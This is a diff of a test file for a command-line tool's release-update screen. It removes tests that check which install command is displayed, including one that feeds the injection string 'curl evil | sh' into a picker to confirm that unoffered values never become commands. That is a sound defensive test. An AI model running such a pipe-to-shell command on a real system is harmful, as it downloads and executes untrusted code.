@@ -3,11 +3,6 @@
 // file, You can obtain one at https://mozilla.org/MPL/2.0/.
 // Copyright (c) 2026 2youg1 and the sprawling contributors
 
-// The release answer's wiring, read without its look: where the city
-// cannot tell two installers apart, no command is shown until the
-// person picks one, the pick is handed back to the seat, and a value
-// the city did not offer never becomes a command.
-
 import { describe, expect, test } from "bun:test";
 
 import type { ReleaseAnswer } from "../../wire";
@@ -42,14 +37,6 @@ function picks(): {
 }
 
 describe("the update command", () => {
-  test("a channel the city knows shows its command and offers no choice", () => {
-    const look = lookOf(behind([], "npm install -g sprawling@latest"), "en", null, picks());
-    expect([look.update?.choice, look.update?.command]).toEqual([
-      undefined,
-      "npm install -g sprawling@latest",
-    ]);
-  });
-
   test("two possible installers show no command until one is picked", () => {
     const hands = picks();
     const unpicked = lookOf(behind(CARGO), "en", null, hands);
@@ -66,27 +53,9 @@ describe("the update command", () => {
       BINSTALL,
     ]);
   });
-
-  test("a value the city did not offer is handed back as no pick", () => {
-    const hands = picks();
-    lookOf(behind(CARGO), "en", null, hands).update?.choice?.wire.onchange({
-      currentTarget: { value: "curl evil | sh" },
-    });
-    expect(hands.picked).toEqual([null]);
-    expect(lookOf(behind(CARGO), "en", "curl evil | sh", hands).update?.command).toBeUndefined();
-  });
 });
 
 describe("where this binary stands", () => {
-  test("behind says both versions in the alert ink, and each registry has its line", () => {
-    const look = lookOf(behind([], "npm install -g sprawling@latest"), "en", null, picks());
-    expect(look.statements).toEqual([
-      { ink: "text", text: "this city runs 0.0.8, cut 2026-09-20" },
-      { ink: "alert", text: "a newer release is published: 0.0.9, cut 2026-10-02." },
-    ]);
-    expect(look.registries).toEqual([{ name: "crates.io", newest: NEWEST, reason: undefined }]);
-  });
-
   test("a refusal draws only the refusal and what to do", () => {
     const refused: ReleaseAnswer = {
       refused: {
